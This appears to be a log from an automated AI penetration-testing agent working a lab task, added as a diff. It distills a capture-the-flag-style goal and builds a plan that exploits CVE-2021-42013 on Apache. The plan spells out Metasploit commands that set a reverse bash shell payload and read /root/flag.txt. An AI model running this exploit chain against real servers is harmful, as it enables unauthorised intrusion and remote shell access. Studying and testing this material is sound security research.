@@ -1,0 +1,133 @@
+2026-08-07 22:28:19,023 - INFO     - Initializing Pinecone-backed MetaBuffer...
+2026-08-07 22:28:19,463 - INFO     - Loaded knowledge base TOC with 1 entries.
+2026-08-07 22:28:21,282 - INFO     - Pinecone index 'autopentest' already exists.
+2026-08-07 22:28:24,271 - INFO     - Connected to Pinecone index 'autopentest'. Stats: {'_response_info': {'raw_headers': {'connection': 'keep-alive',
+                                    'content-length': '233',
+                                    'content-type': 'application/json',
+                                    'date': 'Fri, 07 Aug 2026 15:28:21 GMT',
+                                    'grpc-status': '0',
+                                    'server': 'envoy',
+                                    'x-envoy-upstream-service-time': '53',
+                                    'x-pinecone-request-latency-ms': '52',
+                                    'x-pinecone-response-duration-ms': '54'}},
+ 'dimension': 3072,
+ 'index_fullness': 0.0,
+ 'memoryFullness': 0.0,
+ 'metric': 'cosine',
+ 'namespaces': {'pentest-knowledge-base': {'vector_count': 4587},
+                'tool_usage': {'vector_count': 2593}},
+ 'storageFullness': 0.0,
+ 'total_vector_count': 7180,
+ 'vector_type': 'dense'}
+2026-08-07 22:28:24,271 - WARNING  - Namespace 'bot-meta-buffer' is empty. Populating with initial thought-templates...
+2026-08-07 22:28:24,272 - WARNING  - 'detection_thought_base.txt' is empty, skipping population.
+2026-08-07 22:28:24,272 - INFO     - Step 1: Problem Distillation
+2026-08-07 22:28:26,527 - INFO     - Distilled information: **Distilled Information:**
+
+1. **Key information:**
+   - **CVE ID:** CVE-2021-42013
+   - **CWE ID:** CWE-22 (Improper Limitation of a Pathname to a Restricted Directory / Path Traversal)
+   - **Product:** Apache HTTP Server
+   - **Vulnerable Versions:** 2.4.49 and 2.4.50 (Incomplete fix for CVE-2021-41773)
+   - **Target IP:** 192.168.5.4 (Specific host within the 192.168.5.0/24 network)
+   - **Port:** 80
+   - **Target File / Objective:** Read `/root/flag.txt` (or equivalent path traversal target leading to arbitrary file read/RCE)
+   - **Tool Requirements:** `msfconsole` (specifically avoiding `searchsploit`)
+
+2. **Restriction:**
+   - **Objective:** Discover, verify/exploit the vulnerability on the target machine, interact with the service, configure the appropriate exploit module in `msfconsole`, and retrieve the contents of `flag.txt` from the root user's folder.
+   - **Constraints & Rules:** Must target the specific IP `192.168.5.4` on port 80. Must use `msfconsole` for identifying and running the exploit without relying on `searchsploit`. Must remember to exit `msfconsole` if executing subsequent commands outside the console. No credentials are provided (unauthenticated attack).
+
+3. **Distilled task:**
+   - **Meta-problem:** Develop a detection, verification, and exploitation strategy for Path Traversal and Remote Code Execution vulnerabilities (specifically stemming from incomplete fixes like CVE-2021-42013) in web server products (such as Apache HTTP Server) that can handle variations in target environments, network ranges, and specific file retrieval objectives. The strategy should seamlessly integrate Metasploit modules for automated exploitation, accommodate network-wide target discovery, and adhere strictly to specific toolchains and post-exploitation file access constraints.
+2026-08-07 22:28:26,528 - INFO     - Step 2: Buffer Retrieve - Three-tier retrieval strategy
+2026-08-07 22:28:26,528 - INFO     - Tier 1: Searching for exact CVE-ID match: CVE-2021-42013
+2026-08-07 22:28:27,971 - INFO     - ✗ Tier 1 FAILED: No CVE-ID match for CVE-2021-42013
+2026-08-07 22:28:27,971 - INFO     - Tier 2: Search Agent for CVE-2021-42013
+2026-08-07 22:28:46,662 - INFO     - ✓ Tier 2 SUCCESS: Search Agent produced 1 template(s); using the highest-scored one.
+2026-08-07 22:28:46,662 - INFO     - Using distilled template directly from search_agent (no re-summarize).
+2026-08-07 22:28:46,662 - INFO     - Retrieved template from search_agent, template_id: None
+2026-08-07 22:28:46,663 - INFO     - Step 3: Reasoner Instantiation
+2026-08-07 22:28:49,375 - INFO     - Generated plan: ```json
+{
+  "cve_id": "CVE-2021-42013",
+  "task_summary": "Exploit CVE-2021-42013 on Apache HTTP Server using msfconsole to read flag.txt from the root folder.",
+  "detection_context": {
+    "target_info": "192.168.5.4:80",
+    "vulnerable_component": "Apache HTTP Server 2.4.49 / 2.4.50 (/icons/ or /cgi-bin/)",
+    "detection_principle": "Use msfconsole to find and exploit path traversal and RCE vulnerabilities resulting from incomplete fixes for CVE-2021-41773."
+  },
+  "instructions": [
+    {
+      "step": 1,
+      "phase": "exploitation",
+      "action": "Launch msfconsole interactively",
+      "tool": "msfconsole",
+      "details": "msfconsole"
+    },
+    {
+      "step": 2,
+      "phase": "exploitation",
+      "action": "Search for the CVE exploit module in msfconsole",
+      "tool": "msfconsole",
+      "details": "search cve:2021-42013"
+    },
+    {
+      "step": 3,
+      "phase": "exploitation",
+      "action": "Select the appropriate exploit module from search results",
+      "tool": "msfconsole",
+      "details": "use exploit/multi/http/apache_normalize_path_rce"
+    },
+    {
+      "step": 4,
+      "phase": "exploitation",
+      "action": "Inspect required module options",
+      "tool": "msfconsole",
+      "details": "show options"
+    },
+    {
+      "step": 5,
+      "phase": "exploitation",
+      "action": "Configure target host IP",
+      "tool": "msfconsole",
+      "details": "set RHOSTS 192.168.5.4"
+    },
+    {
+      "step": 6,
+      "phase": "exploitation",
+      "action": "Configure target port",
+      "tool": "msfconsole",
+      "details": "set RPORT 80"
+    },
+    {
+      "step": 7,
+      "phase": "exploitation",
+      "action": "Set the payload to execute commands or achieve a shell",
+      "tool": "msfconsole",
+      "details": "set PAYLOAD cmd/unix/reverse_bash"
+    },
+    {
+      "step": 8,
+      "phase": "exploitation",
+      "action": "Configure payload listener host if required",
+      "tool": "msfconsole",
+      "details": "set LHOST 192.168.5.X"
+    },
+    {
+      "step": 9,
+      "phase": "exploitation",
+      "action": "Execute the exploit module",
+      "tool": "msfconsole",
+      "details": "exploit"
+    },
+    {
+      "step": 10,
+      "phase": "post-exploitation",
+      "action": "Read the flag.txt file from the root folder once session is established",
+      "tool": "msfconsole",
+      "details": "cat /root/flag.txt"
+    }
+  ]
+}
+```
